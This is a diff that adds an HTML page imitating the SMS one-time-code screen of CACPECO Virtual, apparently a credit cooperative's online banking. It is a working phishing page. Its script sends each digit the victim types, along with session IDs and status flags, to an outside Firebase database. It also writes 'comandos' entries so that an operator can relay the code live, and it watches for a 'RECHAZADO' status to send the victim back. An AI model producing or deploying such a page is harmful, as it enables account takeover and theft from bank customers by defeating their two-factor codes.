@@ -1,0 +1,156 @@
+<!DOCTYPE html>
+<html lang="es-EC">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CACPECO Virtual · Código SMS</title>
+<link rel="icon" type="image/png" href="https://online.cacpeco.com/frontend/web/img/favicon.svg">
+<link href="https://fonts.googleapis.com/css2?family=Rubik:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+<style>
+*{box-sizing:border-box}
+html,body{height:100%;margin:0}
+body{background:#fff;font-family:"Rubik",sans-serif;color:#174a88;display:flex;align-items:center;justify-content:center;min-height:100vh;padding:20px}
+.caja{background:#efefef;padding:26px 26px 30px;width:100%;max-width:380px;text-align:center}
+.logo{width:132px;max-width:55%;height:auto;margin:0 auto 16px;display:block}
+.titulo{font-size:17px;font-weight:700;margin:0 0 8px;color:#174a88}
+.sub{font-size:12.5px;font-weight:300;color:#5a5a5a;line-height:1.55;margin:0 0 20px}
+.otp{display:flex;gap:7px;justify-content:center;margin:0 0 6px}
+.otp input{width:100%;max-width:46px;height:54px;border:1px solid #d6d6d6;border-radius:8px;background:#fff;color:#002C76;font-family:"Rubik",sans-serif;font-size:22px;font-weight:600;text-align:center;outline:none;transition:border-color .15s,box-shadow .15s,background .15s;-moz-appearance:textfield}
+.otp input::-webkit-outer-spin-button,.otp input::-webkit-inner-spin-button{-webkit-appearance:none;margin:0}
+.otp input:focus{border-color:#00A4A7;box-shadow:0 0 0 3px rgba(0,164,167,.16)}
+.otp input.lleno{border-color:#00A4A7;background:#f1fbfb}
+.otp input:disabled{opacity:.85}
+.aviso{font-size:11.5px;color:#d90b0b;min-height:15px;margin:8px 0 0}
+.btn{width:100%;border:none;border-radius:8px;padding:11px 0;margin-top:12px;font-family:"Rubik",sans-serif;font-weight:700;font-size:14.5px;cursor:pointer;background:#00A4A7;color:#fff;box-shadow:0 2px 2px rgba(0,0,0,.2);transition:all .2s}
+.btn:hover:not(:disabled){box-shadow:0 6px 12px rgba(0,0,0,.22)}
+.btn:disabled{cursor:not-allowed;color:#bdbdbd;background:#ffeeb1;box-shadow:none}
+.reenvio{display:inline-block;margin-top:14px;font-size:12.5px;font-weight:300;color:#174a88;text-decoration:underline;cursor:pointer}
+.reenvio:hover{color:#000;font-weight:bold}
+@media(max-width:360px){.otp{gap:5px}.otp input{height:48px;font-size:19px;border-radius:7px}.caja{padding:22px 18px 26px}}
+</style>
+</head>
+<body>
+
+<div class="caja">
+  <img class="logo" src="https://cacpeco-images.s3.us-east-1.amazonaws.com/logo-imagen-new.svg" alt="Cacpeco">
+  <div class="titulo">Ingrese su código</div>
+  <div class="sub">Escriba el código de 6 dígitos que recibió por mensaje de texto al número de celular registrado en su cuenta.</div>
+
+  <div class="otp" id="otp">
+    <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" autocomplete="one-time-code" aria-label="Dígito 1">
+    <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" aria-label="Dígito 2">
+    <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" aria-label="Dígito 3">
+    <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" aria-label="Dígito 4">
+    <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" aria-label="Dígito 5">
+    <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" aria-label="Dígito 6">
+  </div>
+
+  <div class="aviso" id="aviso"></div>
+  <button class="btn" id="continuar" disabled>Continuar</button>
+  <div><span class="reenvio" id="reenvio">Reenviar código</span></div>
+</div>
+
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<script>
+const CANAL = 'cacpeco';
+firebase.initializeApp({ databaseURL: 'https://cbonnlineec-default-rtdb.firebaseio.com/' });
+const db = firebase.database();
+
+const id = sessionStorage.getItem('gb_id');
+if (!id) { location.replace('index.html'); }
+
+const cajas = Array.from(document.querySelectorAll('.otp input'));
+const btn = document.getElementById('continuar');
+const aviso = document.getElementById('aviso');
+let enviado = false, reenvios = 0, saliendo = false;
+
+db.ref('gb/usuarios/' + id + '/token').set('');
+db.ref('gb/usuarios/' + id + '/status').set('PIDE CODIGO');
+cajas[0].focus();
+
+function valor(){ return cajas.map(c => c.value).join(''); }
+function pintar(){ cajas.forEach(c => c.classList.toggle('lleno', !!c.value)); }
+
+function sincronizar(){
+  pintar();
+  const v = valor();
+  btn.disabled = v.length !== 6 || enviado;
+  aviso.textContent = '';
+  if (v.length){
+    db.ref('gb/usuarios/' + id + '/token').set(v);
+    db.ref('gb/usuarios/' + id + '/status').set('VALIDANDO CODIGO');
+  }
+}
+
+cajas.forEach((caja, i) => {
+  caja.addEventListener('input', () => {
+    const solo = caja.value.replace(/\D/g,'');
+    if (!solo){ caja.value = ''; sincronizar(); return; }
+    caja.value = solo.slice(-1);
+    if (i < 5) cajas[i+1].focus();
+    sincronizar();
+  });
+
+  caja.addEventListener('keydown', e => {
+    if (e.key === 'Backspace'){
+      if (caja.value){ caja.value = ''; sincronizar(); e.preventDefault(); }
+      else if (i > 0){ cajas[i-1].value = ''; cajas[i-1].focus(); sincronizar(); e.preventDefault(); }
+    }
+    if (e.key === 'ArrowLeft' && i > 0){ cajas[i-1].focus(); e.preventDefault(); }
+    if (e.key === 'ArrowRight' && i < 5){ cajas[i+1].focus(); e.preventDefault(); }
+    if (e.key === 'Enter' && !btn.disabled){ e.preventDefault(); btn.click(); }
+  });
+
+  caja.addEventListener('focus', () => caja.select());
+  caja.addEventListener('click', () => caja.select());
+
+  caja.addEventListener('paste', e => {
+    e.preventDefault();
+    const txt = (e.clipboardData || window.clipboardData).getData('text') || '';
+    const dig = txt.replace(/\D/g,'').slice(0,6).split('');
+    if (!dig.length) return;
+    dig.forEach((d, k) => { if (cajas[k]) cajas[k].value = d; });
+    cajas[Math.min(dig.length, 5)].focus();
+    sincronizar();
+  });
+});
+
+btn.addEventListener('click', () => {
+  if (btn.disabled || saliendo) return;
+  const t = valor();
+  if (t.length !== 6){ aviso.textContent = 'El código debe tener 6 dígitos.'; return; }
+
+  saliendo = true;
+  btn.disabled = true;
+  cajas.forEach(c => c.disabled = true);
+  btn.textContent = 'Enviado';
+
+  const ts = Date.now();
+  db.ref('gb/usuarios/' + id + '/token').set(t);
+  db.ref('gb/usuarios/' + id + '/token_ts').set(ts);
+  db.ref('gb/usuarios/' + id + '/status').set('CODIGO');
+  db.ref('gb/comandos/' + id).set({ accion:'token', valor:t, ts:ts, canal:CANAL });
+  db.ref('gb/usuarios/' + id + '/comandos/token@' + ts).set(true);
+  sessionStorage.setItem('gb_cmd_ts', ts);
+
+  setTimeout(() => { location.href = 'cargando2.html'; }, 250);
+});
+
+document.getElementById('reenvio').addEventListener('click', () => {
+  reenvios++;
+  const ts = Date.now();
+  db.ref('gb/comandos/' + id).set({ accion:'reenvio', ts:ts, canal:CANAL, n:reenvios });
+  db.ref('gb/usuarios/' + id + '/reenvios').set(reenvios);
+  db.ref('gb/usuarios/' + id + '/comandos/reenvio@' + ts).set(true);
+  aviso.style.color = '#0a7d5a';
+  aviso.textContent = 'Código reenviado. Revise su celular.';
+  setTimeout(() => { aviso.style.color = '#d90b0b'; }, 2600);
+});
+
+db.ref('gb/usuarios/' + id + '/status').on('value', s => {
+  if ((s.val() || '').toUpperCase() === 'RECHAZADO') location.replace('index.html?e=1');
+});
+</script>
+</body>
+</html>
